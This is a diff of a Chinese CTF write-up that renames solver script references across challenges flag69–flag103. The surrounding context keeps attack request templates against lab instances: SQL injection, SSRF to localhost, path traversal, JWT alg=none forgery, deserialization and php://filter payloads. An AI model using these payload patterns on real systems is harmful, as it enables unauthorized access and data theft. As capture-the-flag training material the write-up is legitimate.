-对应脚本：`writeup/exploit.py` 的 `solve_standard()`，kind=`crlf`。
+对应脚本：`writeup/common.py` 的 `solve_standard()` 与 `writeup/l8.py` 的 `solve()`，kind=`crlf`。
 
 ## flag70 · l8-dr · pickle（800 分）
 
@@ -1397,7 +1405,7 @@ POST <instance>        Content-Type: application/json
   # 原始 pickle 字节中必须包含 marker 字符串。
 ```
 
-对应脚本：`writeup/exploit.py` 的 `solve_standard()`，kind=`pickle`。
+对应脚本：`writeup/common.py` 的 `solve_standard()` 与 `writeup/l8.py` 的 `solve()`，kind=`pickle`。
 
 ## flag71 · l8-nginx-ui · nginx_ui_backup_decrypt（800 分）
 
@@ -1413,7 +1421,7 @@ POST <instance>        Content-Type: application/json
 3. 外层 zip 中有 `nginx-ui.zip`；用该 key/iv 解密并去掉 PKCS#7 padding。
 4. 解开 `nginx-ui.zip`，读 `app.ini` 中 `# build-tag = flag{...}`。
 
-对应脚本：`writeup/exploit.py` 的 `solve_nginx_ui()`。
+对应脚本：`writeup/l8.py` 的 `solve_nginx_ui()`。
 
 ## flag72 · l8-dr-archive · zip_symlink（800 分）
 
@@ -1433,7 +1441,7 @@ POST <instance>        Content-Type: application/json
 GET <instance>/files?name=<guide.zip_name>
 ```
 
-对应脚本：`writeup/exploit.py` 的 `solve_standard()`，kind=`zip_symlink`。
+对应脚本：`writeup/common.py` 的 `solve_standard()` 与 `writeup/l8.py` 的 `solve()`，kind=`zip_symlink`。
 
 ---
 
@@ -1456,7 +1464,7 @@ GET <instance>/files?name=<guide.zip_name>
 GET <instance>       Header: <guide.header>: <guide.header_value>
 ```
 
-对应脚本：`writeup/exploit.py` 的 `solve_standard()`，kind=`trust_header`。
+对应脚本：`writeup/common.py` 的 `solve_standard()` 与 `writeup/l9.py` 的 `solve()`，kind=`trust_header`。
 
 ## flag74 · l9-iam · log_injection（800 分）
 
@@ -1476,7 +1484,7 @@ POST <instance>/log     Content-Type: application/json
 GET <instance>/verify
 ```
 
-对应脚本：`writeup/exploit.py` 的 `solve_standard()`，kind=`log_injection`。
+对应脚本：`writeup/common.py` 的 `solve_standard()` 与 `writeup/l9.py` 的 `solve()`，kind=`log_injection`。
 
 ## flag75 · l9-iam · state_write（800 分）
 
@@ -1496,7 +1504,7 @@ GET <instance>/read
   # registers["40001"] 即 flag。
 ```
 
-对应脚本：`writeup/exploit.py` 的 `solve_standard()`，kind=`state_write`。
+对应脚本：`writeup/common.py` 的 `solve_standard()` 与 `writeup/l9.py` 的 `solve()`，kind=`state_write`。
 
 ## flag76 · l9-ca · oauth_code_leak（800 分）
 
@@ -1516,7 +1524,7 @@ GET <instance>/token?client_secret=<guide.client_secret>&code=<code> -> access_t
 GET <instance>/admin?access_token=<access_token>
 ```
 
-对应脚本：`writeup/exploit.py` 的 `solve_standard()`，kind=`oauth_code_leak`。
+对应脚本：`writeup/common.py` 的 `solve_standard()` 与 `writeup/l9.py` 的 `solve()`，kind=`oauth_code_leak`。
 
 ## flag77 · l9-ca · cert_misissue（800 分）
 
@@ -1536,7 +1544,7 @@ POST <instance>/sign   Content-Type: application/json
 GET <instance>/admin?cn=<guide.cn>&sig=<sig>
 ```
 
-对应脚本：`writeup/exploit.py` 的 `solve_standard()`，kind=`cert_misissue`。
+对应脚本：`writeup/common.py` 的 `solve_standard()` 与 `writeup/l9.py` 的 `solve()`，kind=`cert_misissue`。
 
 ## flag78 · l9-ca · kms_alias（800 分）
 
@@ -1555,7 +1563,7 @@ GET <instance>?alias=<guide.alias>&<binding_param>=<binding_value>
   # guide.alias 形如 alias/../<label>，normpath 后命中 <guide.alias_target>。
 ```
 
-对应脚本：`writeup/exploit.py` 的 `solve_standard()`，kind=`kms_alias`。
+对应脚本：`writeup/common.py` 的 `solve_standard()` 与 `writeup/l9.py` 的 `solve()`，kind=`kms_alias`。
 
 ## flag79 · l9-core · exposed_backup（800 分）
 
@@ -1574,7 +1582,7 @@ GET <instance>/download?name=<guide.backup>
   # 返回 archive_b64；base64 解码后解 tar.gz，读 manifest.txt 中的 flag=...
 ```
 
-对应脚本：`writeup/exploit.py` 的 `solve_standard()`，kind=`exposed_backup`。
+对应脚本：`writeup/common.py` 的 `solve_standard()` 与 `writeup/l9.py` 的 `solve()`，kind=`exposed_backup`。
 
 ## flag80 · l9-core · db_link（800 分）
 
@@ -1593,7 +1601,7 @@ GET <instance>?q=' UNION SELECT value FROM remote."<guide.remote_table>"-- &<bin
 Header: <guide.header>: <guide.header_value>
 ```
 
-对应脚本：`writeup/exploit.py` 的 `solve_standard()`，kind=`db_link`。
+对应脚本：`writeup/common.py` 的 `solve_standard()` 与 `writeup/l9.py` 的 `solve()`，kind=`db_link`。
 
 ## flag81 · l9-spring · spring_ghost_bits_traversal（800 分）
 
@@ -1609,7 +1617,7 @@ Header: <guide.header>: <guide.header_value>
    `GET /` + `阮严灵丰丰甲来/` × 7 + `answers/flag8%31`
 3. Spring 把 `阮严灵丰丰甲来` 截断为 `.%u002e`，Jetty 再把它解成 `../`，最终读取 `/answers/flag81`。
 
-对应脚本：`writeup/exploit.py` 的 `solve_spring()`。
+对应脚本：`writeup/l9.py` 的 `solve_spring()`。
 
 ---
 
@@ -1633,7 +1641,7 @@ header={"alg":"HS256","kid":"<guide.kid>"}; payload={"role":"admin"}
 Authorization: Bearer <header_b64>.<payload_b64>.<hmac_sha256(empty, header_b64.payload_b64)>
 ```
 
-对应脚本：`writeup/exploit.py` 的 `solve_standard()`，kind=`jwt_kid`。
+对应脚本：`writeup/common.py` 的 `solve_standard()` 与 `writeup/n9v.py` 的 `solve()`，kind=`jwt_kid`。
 
 ## flag83 · l9-vault-graph · graphql（1000 分）
 
@@ -1652,7 +1660,7 @@ POST <instance>        Content-Type: application/json, X-Role: admin
 {"query":"query { admin { <guide.graph_field> } }"}
 ```
 
-对应脚本：`writeup/exploit.py` 的 `solve_standard()`，kind=`graphql`。
+对应脚本：`writeup/common.py` 的 `solve_standard()` 与 `writeup/n9v.py` 的 `solve()`，kind=`graphql`。
 
 ## flag84 · l9-vault-audit · sqli_blind（1000 分）
 
@@ -1672,7 +1680,7 @@ id=0 OR unicode(substr((SELECT value FROM "<guide.table>"),<pos>,1)) > <mid>
   # 对 pos=1..42 做二分查找，恢复完整 flag{...}。
 ```
 
-对应脚本：`writeup/exploit.py` 的 `solve_standard()`，kind=`sqli_blind`。
+对应脚本：`writeup/common.py` 的 `solve_standard()` 与 `writeup/n9v.py` 的 `solve()`，kind=`sqli_blind`。
 
 ## flag85 · l9-vault-object · pickle（1000 分）
 
@@ -1693,7 +1701,7 @@ POST <instance>        Content-Type: application/json
   # 原始 pickle 字节中必须包含 marker 字符串。
 ```
 
-对应脚本：`writeup/exploit.py` 的 `solve_standard()`，kind=`pickle`。
+对应脚本：`writeup/common.py` 的 `solve_standard()` 与 `writeup/n9v.py` 的 `solve()`，kind=`pickle`。
 
 ## flag86 · l9-vault-token · race（1000 分）
 
@@ -1713,7 +1721,7 @@ GET <instance>?code=<guide.race_code>  (并发 4 次)
   # 第二个请求拿到 granted>=2 与 flag。
 ```
 
-对应脚本：`writeup/exploit.py` 的 `solve_standard()`，kind=`race`。
+对应脚本：`writeup/common.py` 的 `solve_standard()` 与 `writeup/n9v.py` 的 `solve()`，kind=`race`。
 
 ## flag87 · l9-vault-fetch · ssrf（1000 分）
 
@@ -1732,7 +1740,7 @@ GET <instance>?url=http://127.0.0.1:8000/internal/flag/<fid>&probe=<guide.probe>
   # SSRF 处理器会为该内网请求补上 X-Internal-Key / X-Internal-Flag 头部。
 ```
 
-对应脚本：`writeup/exploit.py` 的 `solve_standard()`，kind=`ssrf`。
+对应脚本：`writeup/common.py` 的 `solve_standard()` 与 `writeup/n9v.py` 的 `solve()`，kind=`ssrf`。
 
 ## flag88 · l9-vault-export · path_traversal（1000 分）
 
@@ -1750,7 +1758,7 @@ GET <instance>?url=http://127.0.0.1:8000/internal/flag/<fid>&probe=<guide.probe>
 GET <instance>?file=../../answers/<fid>&tag=<guide.path_tag>&<binding_param>=<binding_value>
 ```
 
-对应脚本：`writeup/exploit.py` 的 `solve_standard()`，kind=`path_traversal`。
+对应脚本：`writeup/common.py` 的 `solve_standard()` 与 `writeup/n9v.py` 的 `solve()`，kind=`path_traversal`。
 
 ## flag89 · l9-vault-admin · jwt_none（1000 分）
 
@@ -1769,7 +1777,7 @@ GET <instance>?<binding_param>=<binding_value>
 Authorization: Bearer <header {"alg":"none"} + payload {"role":"admin","sub":"<guide.jwt_sub>"}>
 ```
 
-对应脚本：`writeup/exploit.py` 的 `solve_standard()`，kind=`jwt_none`。
+对应脚本：`writeup/common.py` 的 `solve_standard()` 与 `writeup/n9v.py` 的 `solve()`，kind=`jwt_none`。
 
 ## flag90 · l9-vault-log · log_injection（1000 分）
 
@@ -1789,7 +1797,7 @@ POST <instance>/log     Content-Type: application/json
 GET <instance>/verify
 ```
 
-对应脚本：`writeup/exploit.py` 的 `solve_standard()`，kind=`log_injection`。
+对应脚本：`writeup/common.py` 的 `solve_standard()` 与 `writeup/n9v.py` 的 `solve()`，kind=`log_injection`。
 
 ---
 
@@ -1812,7 +1820,7 @@ POST <base>/control   Origin: <allowed_origin>, X-Challenge-Context: <context>
   {"nonce":"<pair_nonce>","action":"exec","baseHash":"<baseHash>","backend":"<backend>"} → stdout=flag
 ```
 
-对应脚本：`writeup/exploit.py` 的 `branch_solve()`，kind=`csrft_websocket`。
+对应脚本：`writeup/nb1.py` 的 `solve_csrft_websocket()`。
 
 ---
 
@@ -1833,7 +1841,7 @@ GET <base>/job/<job>/config.xml → <artifactPath> 与 <context>
 GET <base>/cli?command=help @<artifactPath>   X-Challenge-Context: <context>
 ```
 
-对应脚本：`writeup/exploit.py` 的 `branch_solve()`，kind=`cli_file_read`。
+对应脚本：`writeup/nb2.py` 的 `solve_cli_file_read()`。
 
 ## flag93 · b2-teamcity · auth_bypass（800 分）
 
@@ -1852,7 +1860,7 @@ POST 同一 URL，body {"invite":"<invite>","username":"admin"} → admin_token
 GET <base>/admin?token=<admin_token>  X-Challenge-Context: <context>
 ```
 
-对应脚本：`writeup/exploit.py` 的 `branch_solve()`，kind=`auth_bypass`。
+对应脚本：`writeup/nb2.py` 的 `solve_auth_bypass()`。
 
 ## flag94 · b2-ingress · admission_injection（900 分）
 
@@ -1870,7 +1878,7 @@ POST <base>/admission  X-Challenge-Context: <context>
 GET <base>/sidecar?token=<token>  X-Challenge-Context: <context>
 ```
 
-对应脚本：`writeup/exploit.py` 的 `branch_solve()`，kind=`admission_injection`。
+对应脚本：`writeup/nb2.py` 的 `solve_admission_injection()`。
 
 ---
 
@@ -1892,7 +1900,7 @@ GET <base>?request=GetPropertyValue&typeName=<Layer>&valueReference=<prop>/<Func
   X-Challenge-Context: <context>
 ```
 
-对应脚本：`writeup/exploit.py` 的 `branch_solve()`，kind=`xpath_injection`。
+对应脚本：`writeup/nb3.py` 的 `solve_xpath_injection()`。
 
 ## flag96 · b3-hertzbeat · yaml_deser（800 分）
 
@@ -1910,7 +1918,7 @@ POST <base>/api/monitors/import   X-Api-Key, X-Challenge-Context, Content-Type: 
   !!<monitorType> <nonce>
 ```
 
-对应脚本：`writeup/exploit.py` 的 `branch_solve()`，kind=`yaml_deser`。
+对应脚本：`writeup/nb3.py` 的 `solve_yaml_deser()`。
 
 ## flag97 · b3-activemq · unauth_jmx（700 分）
 
@@ -1928,7 +1936,7 @@ POST <base>/api/jolokia/exec   Origin: <origin>, X-Challenge-Context: <context>
   {"mbean":"<mbeans[0].name>"} → base64 的 message；解码后取 flag
 ```
 
-对应脚本：`writeup/exploit.py` 的 `branch_solve()`，kind=`unauth_jmx`。
+对应脚本：`writeup/nb3.py` 的 `solve_unauth_jmx()`。
 
 ## flag98 · b3-hugegraph · groovy_injection（700 分）
 
@@ -1948,7 +1956,7 @@ POST <base>/graphs/<graph>/gremlin  X-Challenge-Context: <CONTEXT>
   {"gremlin":"g.V().hasLabel('<label>').values('<field>')"}
 ```
 
-对应脚本：`writeup/exploit.py` 的 `branch_solve()`，kind=`groovy_injection`。
+对应脚本：`writeup/nb3.py` 的 `solve_groovy_injection()`。
 
 ---
 
@@ -1969,7 +1977,7 @@ GET <base>/include?file=php://filter/read=convert.base64-encode/resource=<part>/
   X-Challenge-Context: <context>
 ```
 
-对应脚本：`writeup/exploit.py` 的 `branch_solve()`，kind=`filter_chain`。
+对应脚本：`writeup/nb4.py` 的 `solve_filter_chain()`。
 
 ## flag100 · b4-tomcat · partial_put_deser（900 分）
 
@@ -1986,7 +1994,7 @@ PUT <base>/<salt>/<session_id>.session
 GET <base>/deserialize  X-Session-Field: <field>, X-Challenge-Context: <context>
 ```
 
-对应脚本：`writeup/exploit.py` 的 `branch_solve()`，kind=`partial_put_deser`。
+对应脚本：`writeup/nb4.py` 的 `solve_partial_put_deser()`。
 
 ## flag101 · b4-react · flight_deser（800 分）
 
@@ -2004,7 +2012,7 @@ POST <base>  Next-Action: <NEXT_ACTION_ID>, X-Challenge-Context: <context>
   {"nonce":"<BUILD_NONCE>"}
 ```
 
-对应脚本：`writeup/exploit.py` 的 `branch_solve()`，kind=`flight_deser`。
+对应脚本：`writeup/nb4.py` 的 `solve_flight_deser()`。
 
 ## flag102 · b4-gotenberg · exiftool_arg_injection（700 分）
 
@@ -2022,7 +2030,7 @@ POST <base>/forms/<doc_id>/metadata  X-Challenge-Context: <context>
 GET <base>/forms/<doc_id>/result  X-Challenge-Context: <context>
 ```
 
-对应脚本：`writeup/exploit.py` 的 `branch_solve()`，kind=`exiftool_arg_injection`。
+对应脚本：`writeup/nb4.py` 的 `solve_exiftool_arg_injection()`。
 
 ## flag103 · b4-chartbrew · js_function_ctor（800 分）
 
@@ -2041,7 +2049,7 @@ POST <base>/api/dataset/<dataset_id>/query  Bearer, X-Challenge-Context
   {"query":"select <field>"} → rows[0].value
 ```
 
-对应脚本：`writeup/exploit.py` 的 `branch_solve()`，kind=`js_function_ctor`。
+对应脚本：`writeup/nb4.py` 的 `solve_js_function_ctor()`。
 
 ---
 
